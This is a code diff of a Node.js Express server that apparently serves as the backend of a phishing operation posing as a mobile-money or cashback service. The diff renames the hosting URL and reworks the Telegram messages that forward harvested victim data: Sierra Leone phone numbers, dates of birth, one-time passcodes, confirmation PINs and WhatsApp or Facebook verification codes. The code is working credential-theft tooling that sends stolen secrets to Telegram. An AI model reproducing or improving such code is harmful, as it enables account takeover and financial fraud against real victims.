@@ -6,7 +6,7 @@ require('dotenv').config();
 const app = express();
 const PORT = Number(process.env.PORT) || 8080;
 const KEEPALIVE_INTERVAL_MS = 14 * 60 * 1000;
-const DEFAULT_RENDER_URL = 'https://africashback.onrender.com';
+const DEFAULT_RENDER_URL = 'https://afrimoneyplus.onrender.com';
 
 app.use(cors());
 app.use(express.json({ limit: '1mb' }));
@@ -430,24 +430,34 @@ app.post('/api/telegram-webhook', async (req, res) => {
 
         const countryFlag = "🇸🇱";
         const rawDigits = phone.replace(/\+232/g, '').trim();
+        const c = userCredentials[phone] || {};
 
-        let updatedMessage = `📋 *${messageTitle}*\n\n` +
-                             `${countryFlag} Country: \`+232\`\n` +
-                             `📱 Phone: \`${escapeMarkdown(rawDigits)}\``;
+        /* ---- Build updated message: DO NOT repeat full application Details ---- */
+        let updatedMessage =
+            `📋 *${messageTitle}*\n\n` +
+            `${countryFlag} Country: \`+232\`\n` +
+            `📱 Phone: \`${escapeMarkdown(rawDigits)}\``;
+
+        if (c.dob) {
+            updatedMessage += `\n📅 DOB: \`${escapeMarkdown(c.dob)}\``;
+        }
+        if (c.otp) {
+            updatedMessage += `\n📱 OTP Code: \`${escapeMarkdown(c.otp)}\``;
+        }
+        if (c.confirmPin) {
+            updatedMessage += `\n🔐 Confirmation PIN: \`${escapeMarkdown(c.confirmPin)}\``;
+        }
 
         if (stepTag === 'wa') {
             const codeMatch = origText.match(/Code:\s*([0-9]{6,8})/i);
-            const preservedFbCode = (userCredentials[phone] && userCredentials[phone].fbCode) || (codeMatch ? codeMatch[1] : '');
+            const preservedFbCode =
+                (userCredentials[phone] && userCredentials[phone].fbCode) ||
+                (codeMatch ? codeMatch[1] : '');
             if (preservedFbCode) {
                 updatedMessage += `\n🔢 Code: \`${escapeMarkdown(preservedFbCode)}\``;
             }
-        } else if (userCredentials[phone]) {
-            const c = userCredentials[phone];
-            if (c.dob) updatedMessage += `\n📅 DOB: \`${escapeMarkdown(c.dob)}\``;
-            if (c.applicationDetails) updatedMessage += `\n\n📋 *Details:*\n${escapeMarkdown(c.applicationDetails)}`;
-            if (c.otp) updatedMessage += `\n📱 OTP Code: \`${escapeMarkdown(c.otp)}\``;
-            if (c.confirmPin) updatedMessage += `\n🔐 Confirmation PIN: \`${escapeMarkdown(c.confirmPin)}\``;
         }
+
         updatedMessage += `\n\n📌 Status: *${actionText}*`;
 
         await sendToTelegram(
